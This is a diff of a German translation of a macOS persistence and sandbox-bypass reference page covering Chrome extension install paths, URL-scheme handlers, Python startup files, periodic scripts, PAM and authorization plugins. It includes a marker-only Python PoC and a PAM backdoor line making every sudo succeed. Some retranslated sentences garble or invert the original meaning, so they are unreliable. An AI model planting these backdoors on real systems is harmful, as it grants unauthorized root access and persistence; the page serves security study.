+- **Erzwungene Installation durch Unternehmensrichtlinien** über verwaltete Einstellungen / ein Konfigurationsprofil:
+  - `com.google.Chrome` Schlüssel `ExtensionInstallForcelist` (Brave `com.brave.Browser`, Edge `com.microsoft.Edge`), gelesen aus `/Library/Managed Preferences/` oder ein installiertes `.mobileconfig`
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="beschreibung--ausnutzung-13"></span><span class="translation-source-anchor" id="description--exploitation-20"></span>Beschreibung & Ausnutzung
 
-Dies sind zwei unterschiedliche Installationswege. Die [Chrome-Dokumentation zur externen Installation](https://developer.chrome.com/docs/extensions/how-to/distribute/install-extensions) besagt, dass **Windows- und macOS-Benutzer eine über eine *External Extensions*-Datei angebotene Erweiterung bestätigen und aktivieren müssen**; sie wird nicht allein dadurch ausgeführt, dass diese JSON-Datei geschrieben wird. Für die Installation für alle Benutzer unter macOS muss Chrome außerdem sicherstellen, dass die Datei für externe Erweiterungen vor Änderungen durch nicht privilegierte Benutzer geschützt ist. Eine verwaltete Richtlinie `ExtensionInstallForcelist` oder `ExtensionSettings` kann eine Erweiterung ohne diese Benutzerinteraktion installieren und anheften; [Googles Richtlinienleitfaden für Mac](https://support.google.com/chrome/a/answer/7517624) beschreibt die verwaltete Konfiguration und besagt, dass Benutzer zwangsinstallierte Erweiterungen nicht entfernen können. Das ist ein Richtlinienbereitstellungsweg, kein `defaults write`-Shortcut pro Benutzer.<sup>[[49]](#references)</sup>
+Dies sind zwei verschiedene Installationswege. Chromes [Dokumentation zur externen Installation](https://developer.chrome.com/docs/extensions/how-to/distribute/install-extensions) besagt, dass **Windows- und macOS-Benutzer eine Erweiterung bestätigen und aktivieren müssen**, die über eine *External Extensions*-Datei angeboten wird; sie wird nicht allein dadurch ausgeführt, dass diese JSON-Datei geschrieben wurde. Für eine Installation für alle Benutzer unter macOS verlangt Chrome außerdem, dass die Datei für externe Erweiterungen vor Änderungen durch Benutzer ohne entsprechende Berechtigungen geschützt ist. Eine verwaltete `ExtensionInstallForcelist` oder `ExtensionSettings` Eine Richtlinie kann eine Erweiterung ohne diese Benutzerinteraktion installieren und anheften; [Googles Leitfaden für Mac-Richtlinien](https://support.google.com/chrome/a/answer/7517624) beschreibt die verwaltete Konfiguration und besagt, dass zwangsweise installierte Erweiterungen vom Benutzer nicht entfernt werden können. Das ist ein Bereitstellungsweg für Richtlinien, kein benutzerspezifischer `defaults write` Verknüpfung.<sup>[[49]](#references)</sup>
 
 > [!WARNING]
-> Unter macOS muss ein *External Extensions*-JSON-Manifest auf eine **Chrome Web Store**-Update-URL verweisen, nicht auf eine lokale CRX-Datei. Für die Bereitstellung über verwaltete Richtlinien gelten eigene Enterprise-Voraussetzungen; sie kann eine verwaltete, selbst gehostete Update-URL erlauben. Für eine lokale, entpackte Erweiterung in einem Testprofil ist der Chrome-Entwicklermodus-Schalter `--load-extension=/path` ein separater Mechanismus und macht eine External-Extensions-JSON-Datei nicht selbst ausführend. Ein Schreibvorgang in `Secure Preferences` ist nicht mit einer der beiden dokumentierten Registrierungsarten gleichzusetzen.
+> Unter macOS muss ein JSON-Manifest für *External Extensions* auf eine Update-URL des **Chrome Web Store** verweisen, nicht auf eine lokale CRX-Datei. Die Bereitstellung über verwaltete Richtlinien hat eigene Voraussetzungen für Unternehmen und kann eine verwaltete, selbst gehostete Update-URL erlauben. Für eine lokale, entpackte Erweiterung in einem Testprofil bietet der Entwicklermodus von Chrome `--load-extension=/path` switch ist ein separater Mechanismus und bewirkt nicht, dass eine External-Extensions-JSON-Datei selbstständig ausgeführt wird. Betrachte einen Schreibzugriff auf `Secure Preferences` als gleichwertig mit einem der beiden dokumentierten Registrierungswege.
 
 ```bash
 # In a disposable browser account, propose a Chrome Web Store extension for enablement
@@ -1873,39 +1873,39 @@ cat > "$external_dir/$ext_id.json" <<'JSON'
 JSON
 ```
 
-Chrome in diesem Wegwerfaccount und beobachte die Aktivierungsaufforderung; das eigene Verhalten der Extension ist der Ausführungs-PoC, sobald der Benutzer zustimmt. Entferne nach dem Test das Manifest und deaktiviere/deinstalliere die Extension in diesem Profil. Dieser Pfad wurde im aktiven Chrome-Profil auf dem Research-Mac **nicht** getestet. Der Weg über Managed Policies wurde dort ebenfalls nicht eingerichtet.
+Starte Chrome in diesem Wegwerfkonto und beobachte die Aufforderung zur Aktivierung; das Verhalten der Erweiterung selbst dient als Ausführungs-PoC, sobald der Nutzer zustimmt. Entferne nach dem Test das Manifest und deaktiviere oder deinstalliere die Erweiterung in diesem Profil. Dieser Weg wurde **nicht** im aktiven Chrome-Profil auf dem für die Forschung verwendeten Mac getestet. Auch der Weg über eine verwaltete Richtlinie wurde dort nicht umgesetzt.
 
-Force-install und External Extensions beziehen sich auf Extension-IDs aus dem **Chrome Web Store**; für den Trick auf niedrigerer Ebene, eine lokale Extension unbemerkt einzuschleusen, indem die HMAC-signierte `Secure Preferences` des Profils bearbeitet wird, sowie für anderen Missbrauch von Chromium-Prozessen, siehe:
+Force-install und External Extensions verwenden Erweiterungs-IDs aus dem **Chrome Web Store**. Zum tiefer ansetzenden Trick, eine lokale Erweiterung durch Bearbeiten der HMAC-signierten `Secure Preferences` des Profils unbemerkt einzuschleusen, sowie zu weiteren Missbrauchsmöglichkeiten von Chromium-Prozessen siehe:
 
 {{#ref}}
 macos-security-and-privilege-escalation/macos-proces-abuse/macos-chromium-injection.md
 {{#endref}}
 
-### URL-Schema- und Dateityp-Handler (LaunchServices)
+### <span class="translation-source-anchor" id="url-schema--und-dateityp-handler-launchservices"></span><span class="translation-source-anchor" id="url-scheme--file-type-handlers-launchservices"></span>URL-Schemata und Dateityp-Handler (LaunchServices)
 
-Write-up: [Remote Mac Exploitation Via Custom URL Schemes (Objective-See)](https://objective-see.org/blog/blog_0x38.html)<sup>[[52]](#references)</sup>
+Artikel: [Mac-Fernausnutzung über benutzerdefinierte URL-Schemata (Objective-See)](https://objective-see.org/blog/blog_0x38.html)<sup>[[52]](#references)</sup>
 
-- Nützlich, um die Sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
-  - Der Auslöser ist, dass das Opfer auf einen Link klickt (z. B. in Chrome/Brave/Safari) oder eine Datei des registrierten Typs öffnet
-- TCC-Bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Nützlich zur Umgehung der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+  - Auslöser ist, dass das Opfer auf einen Link klickt (z. B. in Chrome/Brave/Safari) oder eine Datei des registrierten Typs öffnet
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-29"></span>Speicherort
 
-- Ein App-Bundle mit `Info.plist`, in der **`CFBundleURLTypes`/`CFBundleURLSchemes`** (benutzerdefiniertes URL-Schema) oder **`CFBundleDocumentTypes`** (Dateierweiterung/UTI) deklariert sind
-- Effektive benutzerspezifische Standardwerte können in **`~/Library/Preferences/com.apple.LaunchServices/com.apple.launchservices.secure.plist`** (Array `LSHandlers`) erscheinen. Apples unterstützte API zur Auswahl eines Standardhandlers für ein URL-Schema ist `LSSetDefaultHandlerForURLScheme`; das direkte Schreiben in diese plist ist keine dokumentierte Registrierungs- oder Cache-Aktualisierungsmethode.
+- Die `Info.plist` eines App-Bundles, die **`CFBundleURLTypes`/`CFBundleURLSchemes`** (benutzerdefiniertes URL-Schema) oder **`CFBundleDocumentTypes`** (Dateierweiterung/UTI) deklariert
+- Die pro Nutzer geltenden Standardeinstellungen können in **`~/Library/Preferences/com.apple.LaunchServices/com.apple.launchservices.secure.plist`** erscheinen (Array `LSHandlers`). Apples unterstützte API zur Auswahl eines Standard-Handlers für ein URL-Schema ist `LSSetDefaultHandlerForURLScheme`; das direkte Schreiben dieser plist ist keine dokumentierte Methode zur Registrierung oder Cache-Aktualisierung.
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="beschreibung--ausnutzung-14"></span><span class="translation-source-anchor" id="description--exploitation-21"></span>Beschreibung und Ausnutzung
 
-Launch Services bezieht URL-Schema- und Dokumentzuordnungen aus der `Info.plist` einer registrierten App. [Apples Registrierungsleitfaden](https://developer.apple.com/library/archive/documentation/Carbon/Conceptual/LaunchServicesConcepts/LSCTasks/LSCTasks.html) besagt, dass die Registrierung erfolgen kann, wenn Finder die App entdeckt, beim Start oder Login oder über eine explizite Registrierungs-API; eine App irgendwo abzulegen, löst dies nicht garantiert sofort aus. Nach der Registrierung kann das Öffnen einer passenden URL oder eines passenden Dokuments die ausgewählte Handler-App starten, vorbehaltlich der Auswahl des Standardhandlers durch den Benutzer und der normalen macOS-Startprüfungen. Die unterstützte API `LSSetDefaultHandlerForURLScheme` ändert den vom Benutzer bevorzugten URL-Handler; sie bewirkt nicht, dass eine neu abgelegte App automatisch ausgeführt wird.<sup>[[52]](#references)</sup>
+Launch Services entnimmt die Zuordnungen für URL-Schemata und Dokumente der `Info.plist` einer registrierten App. [Apples Leitfaden zur Registrierung](https://developer.apple.com/library/archive/documentation/Carbon/Conceptual/LaunchServicesConcepts/LSCTasks/LSCTasks.html) besagt, dass eine Registrierung erfolgen kann, wenn Finder die App entdeckt, beim Starten oder Anmelden oder über eine explizite Registrierungs-API; eine App lediglich irgendwo abzulegen, löst nicht garantiert sofort eine Registrierung aus. Nach der Registrierung kann das Öffnen einer passenden URL oder eines passenden Dokuments die ausgewählte Handler-App starten, abhängig von der Wahl des Standard-Handlers durch den Nutzer und den üblichen Startprüfungen von macOS. Die unterstützte API `LSSetDefaultHandlerForURLScheme` ändert den vom Nutzer bevorzugten URL-Handler; sie führt nicht dazu, dass eine neu abgelegte App automatisch ausgeführt wird.<sup>[[52]](#references)</sup>
 
 ```bash
 # Inspect known handlers without registering an app or changing defaults
 /System/Library/Frameworks/CoreServices.framework/Frameworks/LaunchServices.framework/Support/lsregister -dump | grep -A3 "scheme:"
 ```
 
-No app was registered, and no handler preference was changed on the macOS 26.5.2 research Mac. To test an actual handler, use a disposable user account, register a marker-only app with a unique scheme, invoke its URL, then remove the app and its registration.
+Auf dem Forschungs-Mac mit macOS 26.5.2 wurde keine App registriert und keine Handler-Präferenz geändert. Um einen tatsächlichen Handler zu testen, verwende ein temporäres Benutzerkonto, registriere eine App, die lediglich eine Markierung setzt, mit einem eindeutigen Schema, rufe ihre URL auf und entferne anschließend die App und ihre Registrierung.
 
-Eine ausführliche Anleitung zum Auflisten und Missbrauchen von Dateierweiterungs- und URL-Scheme-Handlern findest du hier:
+Ausführliche Informationen zum Auflisten und Missbrauchen von Handlern für Dateiendungen und URL-Schemata findest du hier:
 
 {{#ref}}
 macos-security-and-privilege-escalation/macos-file-extension-apps.md
@@ -1913,36 +1913,36 @@ macos-security-and-privilege-escalation/macos-file-extension-apps.md
 
 <a id="python-startup-files-pth--usercustomize--sitecustomize"></a>
 
-### Python-Startdateien (`.pth` / `.start` / `usercustomize` / `sitecustomize`)
+### <span class="translation-source-anchor" id="python-startup-files-pth--start--usercustomize--sitecustomize"></span>Python-Startdateien (`.pth` / `.start` / `usercustomize` / `sitecustomize`)
 
-Writeup: [https://docs.python.org/3/library/site.html](https://docs.python.org/3/library/site.html)<sup>[[56]](#references)</sup>
+Beschreibung: [https://docs.python.org/3/library/site.html](https://docs.python.org/3/library/site.html)<sup>[[56]](#references)</sup>
 
-- Nützlich zum Umgehen der Sandbox: [✅](https://emojipedia.org/check-mark-button)
-  - Wird ausgeführt, wenn der entsprechende Python-Interpreter mit aktiviertem Site-Verzeichnis startet; der Trigger gilt nicht für alle virtuellen Umgebungen, Python-Builds oder Start-Flags
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
-  - Wird mit den Berechtigungen/TCC des Prozesses ausgeführt, der den Interpreter gestartet hat
+- Nützlich zur Umgehung der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+  - Wird ausgeführt, wenn der betreffende Python-Interpreter mit aktiviertem Site-Verzeichnis startet; der Auslöser gilt nicht für alle virtuellen Umgebungen, Python-Builds oder Startoptionen
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
+  - Wird mit den Berechtigungen und TCC-Rechten des Prozesses ausgeführt, der den Interpreter gestartet hat
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-30"></span>Speicherort
 
 - **`$(python3 -m site --user-site)/*.pth`** (macOS-Framework-Builds: `~/Library/Python/<X.Y>/lib/python/site-packages/`)
-  - Kein Root erforderlich (vom Benutzer beschreibbar)
-  - **Trigger**: Start dieser Python-Version mit aktiviertem User-Site; das `site`-Modul verarbeitet `.pth`-Dateien in aktiven Site-Verzeichnissen
-- **`<site-packages>/*.start`** (Python 3.15+; User- oder Interpreter-Site-Verzeichnis)
-  - **Trigger**: Start eines Interpreters, der das Verzeichnis einbindet und `site` lädt.<sup>[[58]](#references)[[59]](#references)</sup>
+  - Keine Root-Rechte erforderlich (vom Benutzer beschreibbar)
+  - **Auslöser**: Start dieses Python-Builds mit aktiviertem Benutzer-Site-Verzeichnis; das Modul `site` verarbeitet `.pth`-Dateien in aktiven Site-Verzeichnissen
+- **`<site-packages>/*.start`** (Python 3.15+; Benutzer- oder Interpreter-Site-Verzeichnis)
+  - **Auslöser**: Start eines Interpreters, der das Verzeichnis einbindet und `site`.<sup>[[58]](#references)[[59]](#references)</sup> lädt
 - **`<user-site>/usercustomize.py`**
-  - Kein Root erforderlich
-  - **Trigger**: Start mit aktiviertem User-Site (wird automatisch von `site` importiert)
+  - Keine Root-Rechte erforderlich
+  - **Auslöser**: Start mit aktiviertem Benutzer-Site-Verzeichnis (automatisch durch `site` importiert)
 - **`<prefix>/site-packages/sitecustomize.py`** (z. B. `/opt/homebrew/lib/python3.13/site-packages/` oder Systempfade)
-  - Root/Admin kann abhängig vom Speicherort des Interpreters erforderlich sein
-  - **Trigger**: Start eines Interpreters, der dieses Site-Verzeichnis einbindet
+  - Je nach Speicherort des Interpreters können Root- oder Administratorrechte erforderlich sein
+  - **Auslöser**: Start eines Interpreters, der dieses Site-Verzeichnis einbindet
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="beschreibung--ausnutzung-15"></span><span class="translation-source-anchor" id="description--exploitation-22"></span>Beschreibung & Ausnutzung
 
-Beim Start importiert Python normalerweise `site` und durchsucht die aktiven `site-packages`-Verzeichnisse nach `.pth`-Dateien. Neben dem Hinzufügen von Pfaden führt eine `.pth`-Zeile, die mit `import ` beginnt, Python-Code aus, selbst wenn das benannte Modul sonst nie verwendet wird. Python versucht außerdem, `sitecustomize` und, **wenn das User-Site aktiviert ist**, `usercustomize` zu importieren.<sup>[[56]](#references)</sup> Der Trigger ist ein späterer Start eines Interpreters, der das geänderte Verzeichnis erkennt. `-S` deaktiviert die Verarbeitung durch `site`; `-s`, `-I` oder `PYTHONNOUSERSITE` deaktivieren die Varianten des **User-Site**. `-I` deaktiviert ein globales `sitecustomize` normalerweise nicht. Virtuelle Umgebungen können das User-Site ebenfalls ausschließen. Prüfe `python3 -m site` für den jeweiligen Interpreter.
+Beim Start importiert Python normalerweise `site` und durchsucht seine aktiven `site-packages`-Verzeichnisse nach `.pth`-Dateien. Eine `.pth`-Zeile, die mit `import ` beginnt, fügt nicht nur Pfade hinzu, sondern führt Python-Code aus, selbst wenn das genannte Modul sonst nie verwendet wird. Python versucht außerdem, `sitecustomize` und, **wenn das Benutzer-Site-Verzeichnis aktiviert ist**, `usercustomize` zu importieren.<sup>[[56]](#references)</sup> Ausgelöst wird dies durch einen späteren Start eines Interpreters, der das veränderte Verzeichnis sieht. `-S` deaktiviert die Verarbeitung von `site`; `-s`, `-I` oder `PYTHONNOUSERSITE` deaktivieren die Varianten im **Benutzer-Site-Verzeichnis**. `-I` deaktiviert ein globales `sitecustomize` im Allgemeinen nicht. Virtuelle Umgebungen können das Benutzer-Site-Verzeichnis ebenfalls ausschließen. Prüfe `python3 -m site` für den jeweiligen Interpreter.
 
-Ab **Python 3.15** kann ein Site-Verzeichnis außerdem `<name>.start` mit einem `pkg.mod:callable`-Einstiegspunkt enthalten. Das Site-Modul importiert dieses Modul und ruft beim Interpreterstart die Funktion ohne Argumente auf, selbst wenn die Anwendung das Paket nie importiert. Beispielsweise ruft eine `foo.start`-Datei mit dem Inhalt `foo.submod:initialize` `foo.submod.initialize()` vor dem Benutzercode auf. Ein Paket oder Akteur, der in ein aktives Site-Verzeichnis schreiben kann, kann diesen Startpfad nutzen; er ist nicht auf macOS beschränkt. Wenn `foo.start` zusammen mit `foo.pth` vorhanden ist, überspringt Python 3.15+ die Importzeilen in `.pth` zugunsten des `.start`-Einstiegspunkts; ältere Interpreter ignorieren `.start` und führen weiterhin die `.pth`-Zeile aus. Dieser Versionsunterschied ist beim Testen eines Wheels über mehrere Interpreter hinweg wichtig.<sup>[[58]](#references)[[59]](#references)[[60]](#references)</sup>
+Unter **Python 3.15 und neuer** kann ein Site-Verzeichnis auch `<name>.start` mit einem `pkg.mod:callable`-Einstiegspunkt enthalten. Das Site-Modul importiert dieses Modul und ruft die Funktion ohne Argumente beim Start des Interpreters auf, selbst wenn die Anwendung das Paket nie importiert. Beispielsweise ruft eine `foo.start`, die `foo.submod:initialize` enthält, `foo.submod.initialize()` vor dem Benutzercode auf. Ein Paket oder Akteur, der in ein aktives Site-Verzeichnis schreiben kann, kann diesen Startpfad nutzen; er ist nicht auf macOS beschränkt. Wenn `foo.start` zusammen mit `foo.pth` vorhanden ist, überspringt Python 3.15+ die `.pth`-Importzeilen zugunsten des `.start`-Eintrags, während ältere Interpreter `.start` ignorieren und die `.pth`-Zeile weiterhin ausführen. Dieser Versionsunterschied ist beim Testen eines Wheels mit verschiedenen Interpretern wichtig.<sup>[[58]](#references)[[59]](#references)[[60]](#references)</sup>
 
-Der folgende PoC wurde unter macOS 26.5.2 ausgeführt. `PYTHONUSERBASE` verschiebt für diesen Test das User-Site in ein temporäres Verzeichnis; das tatsächliche User-Site wird nicht verändert:
+Der folgende PoC wurde unter macOS 26.5.2 ausgeführt. `PYTHONUSERBASE` verlegt das Benutzer-Site-Verzeichnis für diesen Test in ein temporäres Verzeichnis; das tatsächliche Benutzer-Site-Verzeichnis wird nicht verändert:
 
 ```python
 import os, pathlib, subprocess, tempfile
@@ -1967,36 +1967,36 @@ with tempfile.TemporaryDirectory(prefix='ht-python-site-') as root:
     print('pth:', pth_marker.exists(), 'usercustomize:', user_marker.exists())
 ```
 
-Both markers erschienen. Bei diesem Test verhinderten `-s`, `-I` oder `-S` jeweils beide **user-site**-Marker. `sitecustomize` in einem globalen Site-Verzeichnis wurde nicht getestet.
+Beide Marker erschienen. Eine Wiederholung mit `-s`, `-I` oder `-S` verhinderte in diesem Test beide **user-site**-Marker. `sitecustomize` in einem globalen Site-Verzeichnis wurde nicht getestet.
 
-## Root Sandbox Bypass
+## <span class="translation-source-anchor" id="root-sandbox-bypass"></span>Umgehung der Root-Sandbox
 
 > [!TIP]
-> Hier findest du Startorte, die für **sandbox bypass** nützlich sind und es ermöglichen, etwas einfach auszuführen, indem du es **in eine Datei schreibst**, wobei du **root** bist und/oder andere **ungewöhnliche Bedingungen** erforderlich sind.
+> Hier findest du Startorte, die für die **Umgehung der Sandbox** nützlich sind und es dir ermöglichen, etwas einfach durch **Schreiben in eine Datei** auszuführen, wenn du **root** bist und/oder andere **ungewöhnliche Bedingungen erfüllst.**
 
-### Periodic
+### <span class="translation-source-anchor" id="periodic"></span>Periodische Ausführung
 
 > [!CAUTION]
-> **Historischer Mechanismus:** Auf dem Testgerät mit macOS 26.5.2 fehlen `/usr/sbin/periodic`, `/etc/defaults/periodic.conf`, `/etc/periodic` und die Launch-Daemons `com.apple.periodic-*`. Gehe nicht davon aus, dass das Erstellen von `/etc/periodic` auf einem aktuellen System dessen Inhalte ausführt. Prüfe vor der Verwendung des folgenden Beispiels, ob der Befehl und ein aktivierter Scheduler in der jeweiligen Zielversion vorhanden sind.
+> **Historischer Mechanismus:** Auf dem macOS-26.5.2-Testrechner fehlen `/usr/sbin/periodic`, `/etc/defaults/periodic.conf`, `/etc/periodic` und die `com.apple.periodic-*`-Launch-Daemons. Gehe nicht davon aus, dass das Erstellen von `/etc/periodic` auf einem aktuellen System die Ausführung seines Inhalts einplant. Prüfe sowohl das Vorhandensein des Befehls als auch, ob auf der Zielversion ein Scheduler aktiviert ist, bevor du das folgende Beispiel verwendest.
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0019/](https://theevilbit.github.io/beyond/beyond_0019/)<sup>[[27]](#references)</sup>
+Bericht: [https://theevilbit.github.io/beyond/beyond_0019/](https://theevilbit.github.io/beyond/beyond_0019/)<sup>[[27]](#references)</sup>
 
-- Nützlich für sandbox bypass: [🟠](https://emojipedia.org/large-orange-circle)
-  - Du musst jedoch root sein
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Nützlich zur Umgehung der Sandbox: [🟠](https://emojipedia.org/large-orange-circle)
+  - Du musst dafür aber root sein
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-31"></span>Speicherort
 
 - `/etc/periodic/daily`, `/etc/periodic/weekly`, `/etc/periodic/monthly`, `/usr/local/etc/periodic`
-  - Root erforderlich
+  - Root-Rechte erforderlich
   - **Auslöser**: Wenn der Zeitpunkt gekommen ist
 - `/etc/daily.local`, `/etc/weekly.local` oder `/etc/monthly.local`
-  - Root erforderlich
+  - Root-Rechte erforderlich
   - **Auslöser**: Wenn der Zeitpunkt gekommen ist
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="beschreibung--ausnutzung-16"></span><span class="translation-source-anchor" id="description--exploitation-23"></span>Beschreibung und Ausnutzung
 
-In älteren Versionen wurden die periodic-Skripte (**`/etc/periodic`**) durch **Launch-Daemons** in `/System/Library/LaunchDaemons/com.apple.periodic*` eingeplant. Ab macOS Big Sur 11.5 führte der periodic-Runner Skripte in den periodic-Verzeichnissen als **Eigentümer der jeweiligen Datei** aus und schloss damit einen früheren Pfad zur Rechteausweitung.<sup>[[27]](#references)</sup> Die folgenden Befehle und Verzeichnisauflistungen stammen aus historischen Ausgaben und sind kein Testergebnis von macOS 26.5.2.
+Auf älteren Versionen wurde die Ausführung der periodischen Skripte (**`/etc/periodic`**) durch **Launch-Daemons** in `/System/Library/LaunchDaemons/com.apple.periodic*` eingeplant. Ab macOS Big Sur 11.5 führte der Periodic-Runner Skripte in den Periodic-Verzeichnissen als **Eigentümer der jeweiligen Datei** aus und schloss damit einen früheren Weg zur Rechteausweitung.<sup>[[27]](#references)</sup> Die folgenden Befehle und Verzeichnisauflistungen sind historische Ausgaben und kein Testergebnis für macOS 26.5.2.
 
 ```bash
 # Launch daemons that will execute the periodic scripts
@@ -2029,7 +2029,7 @@ total 8
 -rwxr-xr-x  1 root  wheel  620 May 13 00:29 999.local
 ```
 
-Es gibt weitere periodische Skripte, deren Ausführung in **`/etc/defaults/periodic.conf`** angegeben ist:
+Es gibt weitere regelmäßig ausgeführte Skripte, die in **`/etc/defaults/periodic.conf`** angegeben sind:
 
 ```bash
 grep "Local scripts" /etc/defaults/periodic.conf
@@ -2038,45 +2038,45 @@ weekly_local="/etc/weekly.local"			# Local scripts
 monthly_local="/etc/monthly.local"			# Local scripts
 ```
 
-Auf älteren Systemen, auf denen `periodic` und die zugehörigen launch daemons installiert und aktiviert sind, waren `/etc/daily.local`, `/etc/weekly.local` und `/etc/monthly.local` zusätzliche Ausführungspfade. Eine harmlose, schreibgeschützte Prüfung ist:
+Auf älteren Systemen, auf denen `periodic` und die zugehörigen Launch-Daemons installiert und aktiviert waren, stellten `/etc/daily.local`, `/etc/weekly.local` und `/etc/monthly.local` zusätzliche Ausführungspfade dar. Eine unbedenkliche Prüfung ohne Schreibzugriff lautet:
 
 ```bash
 test -x /usr/sbin/periodic && ls /System/Library/LaunchDaemons/com.apple.periodic-*.plist
 ```
 
 > [!WARNING]
-> Die eigentümerbasierte Regel galt für Skripte, die sich direkt in den periodischen Verzeichnissen befanden. Der historische Wrapper `999.local` band früher `/etc/daily.local`, `/etc/weekly.local` oder `/etc/monthly.local` ein, ohne dieselbe Eigentümerprüfung vorzunehmen; wenn der Scheduler als root lief, wurden diese lokalen Dateien als root ausgeführt. Diese Unterscheidung und die Änderung in Big Sur 11.5 sind in der [ursprünglichen Recherche](https://theevilbit.github.io/beyond/beyond_0019/) dokumentiert. Keiner dieser Pfade sollte als aktiv angenommen werden, wenn `periodic` nicht vorhanden ist.
+> Die eigentümerbasierte Regel galt für Skripte direkt in den Periodic-Verzeichnissen. Der historische `999.local`-Wrapper band `/etc/daily.local`, `/etc/weekly.local` oder `/etc/monthly.local` ohne dieselbe Prüfung der Eigentümerschaft ein; wenn der Scheduler als root lief, wurden diese lokalen Dateien als root ausgeführt. Diese Unterscheidung und die Änderung in Big Sur 11.5 sind in der [ursprünglichen Untersuchung](https://theevilbit.github.io/beyond/beyond_0019/) dokumentiert. Bei keinem dieser Pfade sollte davon ausgegangen werden, dass er aktiv ist, wenn `periodic` fehlt.
 
 ### PAM
 
-Writeup: [Linux Hacktricks PAM](../linux-hardening/software-information/pam-pluggable-authentication-modules.md)\
-Writeup: [https://theevilbit.github.io/beyond/beyond_0005/](https://theevilbit.github.io/beyond/beyond_0005/)<sup>[[28]](#references)</sup>
+Ausführliche Beschreibung: [Linux Hacktricks PAM](../linux-hardening/software-information/pam-pluggable-authentication-modules.md)\
+Ausführliche Beschreibung: [https://theevilbit.github.io/beyond/beyond_0005/](https://theevilbit.github.io/beyond/beyond_0005/)<sup>[[28]](#references)</sup>
 
-- Nützlich, um die Sandbox zu umgehen: [🟠](https://emojipedia.org/large-orange-circle)
-  - Dafür musst du jedoch root sein
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Nützlich zur Umgehung der Sandbox: [🟠](https://emojipedia.org/large-orange-circle)
+  - Dafür benötigt man jedoch root-Rechte
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-32"></span>Speicherort
 
-- Root ist immer erforderlich
+- root-Rechte sind immer erforderlich
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="beschreibung--ausnutzung-17"></span><span class="translation-source-anchor" id="description--exploitation-24"></span>Beschreibung und Ausnutzung
 
-Da PAM stärker auf **Persistence** und Malware als auf die einfache Ausführung innerhalb von macOS ausgerichtet ist, bietet dieser Blog keine detaillierte Erklärung. **Lies die Writeups, um diese Technik besser zu verstehen**.<sup>[[28]](#references)</sup>
+Da es bei PAM eher um **Persistenz** und Malware als um eine einfache Ausführung innerhalb von macOS geht, enthält dieser Blog keine ausführliche Erklärung. **Lies die ausführlichen Beschreibungen, um diese Technik besser zu verstehen**.<sup>[[28]](#references)</sup>
 
-Prüfe PAM-Module mit:
+PAM-Module lassen sich wie folgt überprüfen:
 
 ```bash
 ls -l /etc/pam.d
 ```
 
-Eine Persistenz-/Privilege-Escalation-Technik, die PAM ausnutzt, ist so einfach wie das Ändern des Moduls /etc/pam.d/sudo und das Hinzufügen der folgenden Zeile am Anfang:
+Eine Technik zur Persistenz und Rechteausweitung durch Missbrauch von PAM ist ganz einfach: Man ändert das Modul /etc/pam.d/sudo, indem man am Anfang die folgende Zeile hinzufügt:
 
 ```bash
 auth       sufficient     pam_permit.so
 ```
 
-Es wird also **etwa** so aussehen:
+Es wird also **so aussehen** wie etwa das Folgende:
 
 ```bash
 # sudo: auth account password session
@@ -2089,12 +2089,12 @@ password   required       pam_deny.so
 session    required       pam_permit.so
 ```
 
-Und daher wird jeder Versuch, **`sudo` zu verwenden, funktionieren**.
+Und deshalb wird jeder Versuch, **`sudo` zu verwenden, funktionieren**.
 
 > [!CAUTION]
-> Beachte, dass dieses Verzeichnis durch TCC geschützt ist. Daher wird der Benutzer höchstwahrscheinlich aufgefordert, den Zugriff zu erlauben.
+> Beachten Sie, dass dieses Verzeichnis durch TCC geschützt ist. Daher wird der Benutzer höchstwahrscheinlich eine Aufforderung erhalten, den Zugriff zu erlauben.
 
-Ein weiteres gutes Beispiel ist `su`. Hier sieht man, dass es auch möglich ist, den PAM-Modulen Parameter zu übergeben (und man könnte auch diese Datei backdooren):
+Ein weiteres anschauliches Beispiel ist su: Hier sieht man, dass sich auch Parameter an die PAM-Module übergeben lassen (und dass man auch in diese Datei eine Backdoor einbauen könnte):
 
 ```bash
 cat /etc/pam.d/su
@@ -2107,24 +2107,24 @@ password   required       pam_opendirectory.so
 session    required       pam_launchd.so
 ```
 
-### Autorisierungs-Plugins
+### <span class="translation-source-anchor" id="authorization-plugins"></span>Autorisierungs-Plugins
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0028/](https://theevilbit.github.io/beyond/beyond_0028/)<sup>[[29]](#references)</sup>\
-Writeup: [https://posts.specterops.io/persistent-credential-theft-with-authorization-plugins-d17b34719d65](https://posts.specterops.io/persistent-credential-theft-with-authorization-plugins-d17b34719d65)<sup>[[30]](#references)</sup>
+Artikel: [https://theevilbit.github.io/beyond/beyond_0028/](https://theevilbit.github.io/beyond/beyond_0028/)<sup>[[29]](#references)</sup>\
+Artikel: [https://posts.specterops.io/persistent-credential-theft-with-authorization-plugins-d17b34719d65](https://posts.specterops.io/persistent-credential-theft-with-authorization-plugins-d17b34719d65)<sup>[[30]](#references)</sup>
 
-- Nützlich, um die Sandbox zu umgehen: [🟠](https://emojipedia.org/large-orange-circle)
-  - Dafür musst du jedoch root sein und zusätzliche Konfigurationen vornehmen
-- TCC-bypass: ???
+- Nützlich zur Umgehung der Sandbox: [🟠](https://emojipedia.org/large-orange-circle)
+  - Dafür benötigst du jedoch root-Rechte und musst zusätzliche Konfigurationen vornehmen
